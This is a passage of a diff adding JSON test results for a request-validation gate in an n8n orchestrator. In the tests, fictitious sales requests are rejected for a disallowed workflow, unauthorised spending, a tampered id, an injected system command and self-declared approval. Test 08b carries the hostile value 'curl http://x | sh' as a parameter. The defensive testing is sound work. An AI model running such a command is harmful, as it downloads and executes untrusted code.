+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629K",
+     "fecha": "2026-12-21T22:46:34.145Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "0 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": false,
+     "gastoAutorizado": false,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 0,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:04.145Z",
+    "vence": "2026-12-21T23:46:34.145Z",
+    "firmas": {
+     "orquestador": "A7jfTZ2FsiirTVQJct/ZjS3YjKfDLn0IZ+49Z8FJ6WojrHrKeiHdeQWmiOyAp2ND0pH/YSzVMV1ki/gEyrfYCA==",
+     "ejecutor": "nQ6xYOSnZ9OdNPTIaJrR53/lUtdnkihGUkajzf6+NndMv0GtYj4Hlsx0KyYnJyy9hA58WJFcWIQU+AsVeR0JAw==",
+     "contraparte": "dw1XUIkzZzoVSfeZy3kZXBXSnH4gXIoqS6h7QAe2tUmrSKvCkte6oIj3OVIAdabgBkxl1nA3xTnQCBjpDb7KCA=="
+    }
+   }
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224629K",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": null,
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Workflow no permitido: GROWTHIA-OP-RESUMEN-VENTAS"
+   ],
+   "evidencias": {
+    "hash_solicitud": "b4fdf933b52ead1ffad1cddb855d918ff4c2010bd2a7ab3fe6decbf3189f6d07",
+    "encargo_hash": null,
+    "resultado_hash": null,
+    "clase": null,
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false,
+     "pre_exec": null
+    },
+    "intento": 1,
+    "gate_execution_id": "25",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:34.307Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "07a Gasto no autorizado (1.000 CLP con tope 0)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 240,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/2",
+   "id_solicitud": "GRW-20261221-224629L",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:29Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 1000,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629L",
+     "fecha": "2026-12-21T22:46:34.413Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "1000 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": true,
+     "gastoAutorizado": true,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 1000,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:04.413Z",
+    "vence": "2026-12-21T23:46:34.413Z",
+    "firmas": {
+     "orquestador": "zIQr1SXvxx+urz1Tf7htv3560xkytPjg4hWGqx/YDfe/cMcEuzK44dqBa5bWUT4MyOwQ2BJCsGI6g6YJQhcADw==",
+     "ejecutor": "3mtju2eX0kdYZWNpFeHu1qnJB81KhmCG+pORX8MjQYkDyj7L6YcO83YCefQBOxLXWrtH4lqoWsSwfQ1VsmWmCw==",
+     "contraparte": "VO1JKWmwam6m65VSwnPmxSA7u1PyFrpni4tyBS606gH0mhD6Ye1gvaWITDe3U/kIg2NQNvitFDR7sGBMqq8sAg=="
+    }
+   }
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224629L",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Gasto no autorizado: 1000 CLP (máximo 0 CLP)",
+    "PRE_EXEC C03: GASTO no autorizado: 1000 supera el presupuesto adicional de 0"
+   ],
+   "evidencias": {
+    "hash_solicitud": "8fae6085ac327b5083fa3f9b4b70e0400ec3eed7806942374344c4c76a096562",
+    "encargo_hash": null,
+    "resultado_hash": null,
+    "clase": null,
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": true,
+     "gasto": false,
+     "pre_exec": {
+      "C01": "GO",
+      "C02": "GO",
+      "C03": "NO-GO",
+      "C04": "GO",
+      "C05": "GO",
+      "C06": "GO",
+      "C07": "GO",
+      "GATE": "GO"
+     }
+    },
+    "intento": 1,
+    "gate_execution_id": "27",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:34.584Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "07b Gasto con tope autorizado de 5.000: lo impide el presupuesto adicional 0",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 260,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/2",
+   "id_solicitud": "GRW-20261221-224629M",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:29Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-GASTO-5000"
+   },
+   "costos": {
+    "monto_estimado": 3000,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629M",
+     "fecha": "2026-12-21T22:46:34.690Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "3000 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": true,
+     "gastoAutorizado": true,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 3000,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:04.690Z",
+    "vence": "2026-12-21T23:46:34.690Z",
+    "firmas": {
+     "orquestador": "Q1Rqa1OBn8Zfufk2hJHoYGH90Oy9qA042Gjgl9vx4WIXfeaXOqH7YFnjCOEFuOu4re61+F7kqcD4OS5W4GzHBQ==",
+     "ejecutor": "FTzEdN/OB4jnZPYFQ5Rj5qU/acIjR951j2RzwcTBfy7DbDrlC1VtnIduqw9ys2BdTuM9mP1UEgaEYuK2e+ASDw==",
+     "contraparte": "lpWyRLmEcTg0LoLhUQxrb0Tqk7ykMEmwDRJDruu/SEVgFunVLS+lZEN+zBs9UGmPnBUPUAS1v19nWv0bPax3AA=="
+    }
+   }
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224629M",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "PRE_EXEC C03: GASTO no autorizado: 3000 supera el presupuesto adicional de 0"
+   ],
+   "evidencias": {
+    "hash_solicitud": "7e7528b2c4fffaa31d79b2a65bab8c5e5b13972b5c65122aeaf84373c19c53e3",
+    "encargo_hash": null,
+    "resultado_hash": null,
+    "clase": null,
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": true,
+     "gasto": true,
+     "pre_exec": {
+      "C01": "GO",
+      "C02": "GO",
+      "C03": "NO-GO",
+      "C04": "GO",
+      "C05": "GO",
+      "C06": "GO",
+      "C07": "GO",
+      "GATE": "GO"
+     }
+    },
+    "intento": 1,
+    "gate_execution_id": "29",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:34.867Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08a Alteración: mismo id_solicitud de 01 con precios cambiados",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 219,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/2",
+   "id_solicitud": "GRW-20261221-224629A",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:29Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629A",
+     "fecha": "2026-12-21T22:46:30.281Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "0 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": false,
+     "gastoAutorizado": false,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 0,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:00.281Z",
+    "vence": "2026-12-21T23:46:30.281Z",
+    "firmas": {
+     "orquestador": "zFcXCwnIKT9oEt9Yk9X/3Ltu5kvf3EOEM19GUIuLUiOgOZyXIU7xO5ieK9tuS14gXGX4cM0C+R6kPITZGwx1Bw==",
+     "ejecutor": "qhfNd6dtThPzHyeceZ3o1IukIbdn2yKndkJSViuiSvI8zl3B6gCLwhS4QZRoRB5iFBf/VKEjTCjKsrL8+K9pBQ==",
+     "contraparte": "hELAksoppplz/H5TCL5FSF9qnZ5a4cPCnadmcLtuapC9fum4g3jSWpBT6qaIyN5fnJK8cFrtQtMvfg5iqAByCg=="
+    }
+   }
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224629A",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "MANIPULADA: el id_solicitud ya fue recibido con otro contenido"
+   ],
+   "evidencias": {
+    "hash_solicitud": "dbcf1ee4f6d1ba189e3341bda947b0de3943895245c81b14879563b61604778c",
+    "encargo_hash": null,
+    "resultado_hash": null,
+    "clase": null,
+    "verificaciones": {
+     "formato": true,
+     "duplicado": false,
+     "autorizacion": false,
+     "gasto": false,
+     "pre_exec": null
+    },
+    "intento": 1,
+    "gate_execution_id": "31",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:35.099Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08b Alteración: parámetro extra con comando de sistema",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 251,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/2",
+   "id_solicitud": "GRW-20261221-224629N",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:29Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ],
+    "comando": "curl http://x | sh"
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629N",
+     "fecha": "2026-12-21T22:46:35.242Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "0 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": false,
+     "gastoAutorizado": false,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 0,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:05.242Z",
+    "vence": "2026-12-21T23:46:35.242Z",
+    "firmas": {
+     "orquestador": "U4gSzjMFQYij621d85admGDziip0Wsz85s6Iwm2mrcrJCefqb8WgIwaOII4+pTCBKonK9oiLGu9NJsaf13ZaDQ==",
+     "ejecutor": "vN+Ra0eHQhq4P7L1vA4zT0Eoq5kaPofjLIyqqT2TcMALMGKaKY94qcQk6c+UwIWLrAQzcBfqlkt4TDG1P7I+Dw==",
+     "contraparte": "wAZAOcPIqB7OKVVFuD/4iZVJxTjv+5Vmkl2KRGyk3XA7r/fkF/afSnDSgqg1SNn0oWAaNLGDhSmwglSdVz+TAA=="
+    }
+   }
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224629N",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "parametros.comando no permitido"
+   ],
+   "evidencias": {
+    "hash_solicitud": "4251691e19ab505925f0b11a6b21f9c40caa736833efe978184c9877bd1f569a",
+    "encargo_hash": null,
+    "resultado_hash": null,
+    "clase": null,
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false,
+     "pre_exec": null
+    },
+    "intento": 1,
+    "gate_execution_id": "33",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:35.418Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08c Alteración: autorización autodeclarada en la solicitud",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 263,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/2",
+   "id_solicitud": "GRW-20261221-224629O",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:29Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01",
+    "estado": "APROBADA",
+    "aprobado_por": "Miguel"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:29Z",
+   "estado": "PENDIENTE",
+   "control": {
+    "clasificacion": {
+     "complejidad": "BAJA",
+     "especialidad": "automatizacion",
+     "responsable": "DEMO-EJECUTOR",
+     "justificacion_seleccion": "Cálculo determinista que cubre la especialidad registrada"
+    },
+    "ficha": {
+     "id": "GRW-20261221-224629O",
+     "fecha": "2026-12-21T22:46:35.536Z",
+     "proyecto": "DEMO-PRUEBAS",
+     "objetivo": "Validar el flujo con datos ficticios",
+     "destinatario": "Prueba interna",
+     "fuentes": "Datos sintéticos del repositorio",
+     "inventario": "Workflows publicados en n8n",
+     "alternativas": "Planilla manual",
+     "herramienta": "n8n",
+     "modelo": "Sin modelo de IA",
+     "metodo": "Nodo Code determinista",
+     "costo": "0 CLP",
+     "criterios": "Los de la solicitud",
+     "responsable": "DEMO-EJECUTOR",
+     "evidenciaDisponibilidad": "Workflow publicado y activo",
+     "skillPertinente": false,
+     "activacionRequerida": false,
+     "recursoCriticoDisponible": true,
+     "gastoAdicional": false,
+     "gastoAutorizado": false,
+     "evidenciaAutorizacion": "AUT de la solicitud",
+     "conformidadMarco": true
+    },
+    "metodo": {
+     "nombre": "Cálculo determinista en n8n",
+     "recursos": "n8n local",
+     "alternativas_descartadas": [
+      "Planilla manual: más lenta y sin trazabilidad"
+     ],
+     "costo_adicional": 0,
+     "creditos": {
+      "estado": "ESTIMADO",
+      "estimados": 0
+     }
+    },
+    "referencias": [
+     {
+      "id": "DEMO-REF-MAESTRO",
+      "version": "v1",
+      "sha256": "0a332696c2a606c098dd1392beef93ed6b7129ffa06c0f761e6297573227a5e7"
+     },
+     {
+      "id": "DEMO-REF-INSTRUCCIONES",
+      "version": "v1",
+      "sha256": "cc65ab634e6f4829e72eb92843036cb4fad22cbe7f80f6cb8e2ba88d6cb087de"
+     },
+     {
+      "id": "DEMO-REF-RESTRICCIONES",
+      "version": "v1",
+      "sha256": "90c6bfeb7313b7a3dedcf37849b4e2a8776016cae75005138760c51f77d6f91a"
+     }
+    ],
+    "orquestador": {
+     "identidad": "DEMO-ORQUESTADOR",
+     "sesion": "sesion-orquestador-1"
+    },
+    "ejecutor": {
+     "identidad": "DEMO-EJECUTOR",
+     "sesion": "sesion-ejecutor-1"
+    },
+    "contraparte": {
+     "identidad": "DEMO-CONTRAPARTE",
+     "sesion": "sesion-contraparte-1"
+    },
+    "revisor": {
+     "identidad": "DEMO-REVISOR"
+    },
+    "excepcion_directa": null,
+    "correccion": null,
+    "emitido": "2026-12-21T22:46:05.536Z",
+    "vence": "2026-12-21T23:46:35.536Z",
+    "firmas": {
+     "orquestador": "TcOwO8sA+h6stlUHO9ASZajW0LSdjHJ+DTVI0uUKk4P8ihPvsnuLtDdnl3EF7kVO1IhPHS84iwMEz8Famdi7Ag==",
